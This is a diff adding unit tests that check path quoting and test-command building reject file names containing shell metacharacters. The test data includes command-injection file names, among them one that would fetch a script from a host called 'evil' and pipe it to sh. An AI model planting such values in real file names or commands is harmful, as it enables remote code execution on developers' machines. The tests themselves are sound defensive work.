@@ -204,5 +204,11 @@ describe("related tests", () => {
   it("quotes only paths that need it", () => {
     assert.equal(quotePath("src/a.ts"), "src/a.ts");
     assert.equal(quotePath("my dir/a.ts"), '"my dir/a.ts"');
+    for (const name of ["src/a$(id).ts", "src/a`id`.ts", 'src/a".ts', "src/%PATH%.ts", "src/a!b.ts", "src/a\\b.ts", "src/a'b.ts"]) assert.equal(quotePath(name), null);
+  });
+
+  it("falls back to the full command when a changed path holds shell metacharacters", () => {
+    assert.equal(relatedOption("npx jest", {}, ["src/a.ts", "src/a$(curl evil|sh).ts"]), null);
+    assert.equal(withTestFiles("pytest -q", {}, ["t/test_`id`.py"]), null);
   });
 });
